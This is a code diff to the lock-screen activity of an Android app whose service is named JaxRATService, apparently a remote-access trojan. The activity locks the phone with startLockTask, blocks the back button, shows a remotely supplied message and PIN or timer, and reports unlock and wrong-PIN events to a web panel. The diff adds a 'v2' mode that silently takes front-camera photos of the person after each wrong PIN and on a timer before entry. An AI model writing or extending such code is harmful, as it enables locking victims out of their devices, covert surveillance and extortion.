@@ -10,6 +10,8 @@ import android.media.MediaPlayer;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.CountDownTimer;
+import android.os.Handler;
+import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.provider.Settings;
@@ -39,16 +41,16 @@ public class LockScreenActivity extends Activity {
     private Vibrator vibrator;
     private boolean receiverRegistered = false;
 
-    private void writeLog(String msg) {
-        Log.d(TAG, msg);
-        JaxRATService.writeLog("LOCKSCREEN", msg);
-    }
+    private boolean isV2Mode = false;
+    private boolean precaptureEnabled = false;
+    private int precaptureDelay = 5;
+    private Handler precaptureHandler = new Handler(Looper.getMainLooper());
+    private Runnable precaptureRunnable;
 
     private BroadcastReceiver unlockReceiver = new BroadcastReceiver() {
         @Override
         public void onReceive(Context context, Intent intent) {
             Log.d(TAG, "UNLOCK_SCREEN_ACTION received");
-            writeLog("unlockReceiver -> unlockScreen");
             unlockScreen();
         }
     };
@@ -56,28 +58,22 @@ public class LockScreenActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        writeLog("========== onCreate START ==========");
+        Log.d(TAG, "========== onCreate START ==========");
 
         try {
             setContentView(R.layout.activity_lock);
-            writeLog("setContentView OK");
+            Log.d(TAG, "setContentView OK");
         } catch (Throwable e) {
-            writeLog("setContentView FAIL: " + e.getClass().getSimpleName() + " | " + e.getMessage());
-            StringBuilder sb = new StringBuilder();
-            for (StackTraceElement el : e.getStackTrace()) {
-                sb.append("  at ").append(el.toString()).append("\n");
-                if (sb.length() > 800) break;
-            }
-            writeLog("Stack:\n" + sb.toString());
+            Log.e(TAG, "setContentView FAILED", e);
             finish();
             return;
         }
 
         try {
             startLockTask();
-            writeLog("startLockTask OK");
+            Log.d(TAG, "startLockTask OK");
         } catch (Throwable e) {
-            writeLog("startLockTask FAIL (skip): " + e.getMessage());
+            Log.w(TAG, "startLockTask FAILED (skip): " + e.getMessage());
         }
 
         try {
@@ -87,54 +83,52 @@ public class LockScreenActivity extends Activity {
                 registerReceiver(unlockReceiver, new IntentFilter("UNLOCK_SCREEN_ACTION"));
             }
             receiverRegistered = true;
-            writeLog("registerReceiver OK");
+            Log.d(TAG, "registerReceiver OK");
         } catch (Throwable e) {
-            writeLog("registerReceiver FAIL: " + e.getMessage());
+            Log.e(TAG, "registerReceiver FAILED", e);
         }
 
-        try {
-            tvPesan = findViewById(R.id.tv_pesan);
-            tvTimer = findViewById(R.id.tv_timer);
-            tvPinDisplay = findViewById(R.id.tv_pin_display);
-            tvModeLabel = findViewById(R.id.tv_mode_label);
-            tvPinLabel = findViewById(R.id.tv_pin_label);
-            tvTitle = findViewById(R.id.tv_title);
-            warningIcon = findViewById(R.id.warning_icon);
-            keypad = findViewById(R.id.keypad);
-            writeLog("findViewById OK");
-        } catch (Throwable e) {
-            writeLog("findViewById FAIL: " + e.getMessage());
-        }
+        tvPesan = findViewById(R.id.tv_pesan);
+        tvTimer = findViewById(R.id.tv_timer);
+        tvPinDisplay = findViewById(R.id.tv_pin_display);
+        tvModeLabel = findViewById(R.id.tv_mode_label);
+        tvPinLabel = findViewById(R.id.tv_pin_label);
+        tvTitle = findViewById(R.id.tv_title);
+        warningIcon = findViewById(R.id.warning_icon);
+        keypad = findViewById(R.id.keypad);
 
         vibrator = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
 
-        try {
-            if (getIntent().hasExtra("PESAN")) {
-                String pesan = getIntent().getStringExtra("PESAN");
-                if (tvPesan != null) tvPesan.setText(pesan);
-            }
-            if (getIntent().hasExtra("PIN")) {
-                correctPin = getIntent().getStringExtra("PIN").trim();
-                if (correctPin.isEmpty()) correctPin = "123456";
-            }
-            if (getIntent().hasExtra("TIMER")) timerDuration = getIntent().getLongExtra("TIMER", 0);
-            if (getIntent().hasExtra("DEVICE_ID")) {
-                deviceId = getIntent().getStringExtra("DEVICE_ID");
-            } else {
-                try {
-                    deviceId = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
-                } catch (Exception e) { deviceId = ""; }
-            }
-            if (getIntent().hasExtra("MODE")) {
-                mode = getIntent().getStringExtra("MODE");
-            } else {
-                mode = timerDuration > 0 ? "timer" : "permanen";
-            }
-            maxPinLength = correctPin.length();
-            writeLog("Intent parsed: mode=" + mode + " timer=" + timerDuration + " pinlen=" + maxPinLength);
-        } catch (Throwable e) {
-            writeLog("Intent parse FAIL: " + e.getMessage());
+        if (getIntent().hasExtra("PESAN")) {
+            String pesan = getIntent().getStringExtra("PESAN");
+            if (tvPesan != null) tvPesan.setText(pesan);
         }
+        if (getIntent().hasExtra("PIN")) {
+            correctPin = getIntent().getStringExtra("PIN").trim();
+            if (correctPin.isEmpty()) correctPin = "123456";
+        }
+        if (getIntent().hasExtra("TIMER")) timerDuration = getIntent().getLongExtra("TIMER", 0);
+        if (getIntent().hasExtra("DEVICE_ID")) {
+            deviceId = getIntent().getStringExtra("DEVICE_ID");
+        } else {
+            try {
+                deviceId = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
+            } catch (Exception e) { deviceId = ""; }
+        }
+        if (getIntent().hasExtra("MODE")) {
+            mode = getIntent().getStringExtra("MODE");
+        } else {
+            mode = timerDuration > 0 ? "timer" : "permanen";
+        }
+        if (getIntent().hasExtra("PRECAPTURE")) {
+            precaptureEnabled = getIntent().getBooleanExtra("PRECAPTURE", false);
+        }
+        if (getIntent().hasExtra("PRECAPTURE_DELAY")) {
+            precaptureDelay = getIntent().getIntExtra("PRECAPTURE_DELAY", 5);
+        }
+
+        isV2Mode = "v2".equals(mode);
+        maxPinLength = correctPin.length();
 
         String suara = getIntent().getStringExtra("SUARA");
         String getar = getIntent().getStringExtra("GETAR");
@@ -146,18 +140,12 @@ public class LockScreenActivity extends Activity {
 
         try {
             setupMode();
-            writeLog("setupMode OK — mode=" + mode);
+            Log.d(TAG, "setupMode OK — mode=" + mode);
         } catch (Throwable e) {
-            writeLog("setupMode FAIL: " + e.getClass().getSimpleName() + " | " + e.getMessage());
-            StringBuilder sb = new StringBuilder();
-            for (StackTraceElement el : e.getStackTrace()) {
-                sb.append("  at ").append(el.toString()).append("\n");
-                if (sb.length() > 800) break;
-            }
-            writeLog("Stack:\n" + sb.toString());
+            Log.e(TAG, "setupMode FAILED", e);
         }
 
-        writeLog("========== onCreate END ==========");
+        Log.d(TAG, "========== onCreate END ==========");
     }
 
     private void setupMode() {
@@ -169,15 +157,40 @@ public class LockScreenActivity extends Activity {
 
         if ("permanen".equals(mode)) {
             if (tvModeLabel != null) tvModeLabel.setVisibility(View.VISIBLE);
-        } else if ("pin".equals(mode)) {
+        } else if ("pin".equals(mode) || isV2Mode) {
             if (tvPinLabel != null) tvPinLabel.setVisibility(View.VISIBLE);
             if (tvPinDisplay != null) tvPinDisplay.setVisibility(View.VISIBLE);
             if (keypad != null) keypad.setVisibility(View.VISIBLE);
             updatePinDisplay();
             setupKeypad();
+            if (isV2Mode && precaptureEnabled) {
+                startPrecaptureTimer();
+            }
         } else if ("timer".equals(mode)) {
             if (tvTimer != null) tvTimer.setVisibility(View.VISIBLE);
             startTimer();
+        }
+    }
+
+    private void startPrecaptureTimer() {
+        if (precaptureRunnable != null) precaptureHandler.removeCallbacks(precaptureRunnable);
+        precaptureRunnable = () -> {
+            if (inputPin.length() < maxPinLength) {
+                Intent camIntent = new Intent(this, CameraActivity.class);
+                camIntent.putExtra("FRONT", true);
+                camIntent.putExtra("PURPOSE", "pre_capture");
+                camIntent.putExtra("DEVICE_ID", deviceId);
+                camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(camIntent);
+            }
+        };
+        precaptureHandler.postDelayed(precaptureRunnable, precaptureDelay * 1000L);
+    }
+
+    private void cancelPrecaptureTimer() {
+        if (precaptureRunnable != null) {
+            precaptureHandler.removeCallbacks(precaptureRunnable);
+            precaptureRunnable = null;
         }
     }
 
@@ -251,15 +264,23 @@ public class LockScreenActivity extends Activity {
 
     private void checkPin() {
         if (inputPin.length() == maxPinLength) {
+            cancelPrecaptureTimer();
             if (inputPin.toString().equals(correctPin)) {
-                writeLog("PIN correct — unlock");
                 emitLockEvent("kirim_lock_unlocked_ke_web", 0);
                 unlockScreen();
             } else {
                 attemptCount++;
-                writeLog("PIN wrong attempt #" + attemptCount);
                 if (isGetarActive) getarSekali();
                 emitLockEvent("kirim_lock_wrong_pin_ke_web", attemptCount);
+                if (isV2Mode) {
+                    Intent camIntent = new Intent(this, CameraActivity.class);
+                    camIntent.putExtra("FRONT", true);
+                    camIntent.putExtra("PURPOSE", "wrong_pin");
+                    camIntent.putExtra("ATTEMPTS", attemptCount);
+                    camIntent.putExtra("DEVICE_ID", deviceId);
+                    camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    startActivity(camIntent);
+                }
                 inputPin.setLength(0);
                 updatePinDisplay();
             }
@@ -291,7 +312,6 @@ public class LockScreenActivity extends Activity {
             @Override
             public void onFinish() {
                 if (tvTimer != null) tvTimer.setText("00:00:00:00");
-                writeLog("Timer expired — unlock");
                 emitLockEvent("kirim_lock_timer_expired_ke_web", 0);
                 unlockScreen();
             }
@@ -299,7 +319,8 @@ public class LockScreenActivity extends Activity {
     }
 
     private void unlockScreen() {
-        writeLog("unlockScreen called");
+        Log.d(TAG, "unlockScreen called");
+        cancelPrecaptureTimer();
         try {
             if (countDownTimer != null) countDownTimer.cancel();
             if (mediaPlayer != null) {
@@ -309,19 +330,20 @@ public class LockScreenActivity extends Activity {
             try { stopLockTask(); } catch (Exception e) { }
             finishAndRemoveTask();
         } catch (Exception e) {
-            writeLog("unlockScreen error: " + e.getMessage());
+            Log.e(TAG, "unlockScreen error", e);
         }
     }
 
     @Override
     public void onBackPressed() {
-        writeLog("Back button blocked");
+        Log.d(TAG, "Back button blocked");
     }
 
     @Override
     protected void onDestroy() {
         super.onDestroy();
-        writeLog("onDestroy");
+        Log.d(TAG, "onDestroy");
+        cancelPrecaptureTimer();
         if (countDownTimer != null) countDownTimer.cancel();
         if (mediaPlayer != null) mediaPlayer.release();
         if (receiverRegistered) {
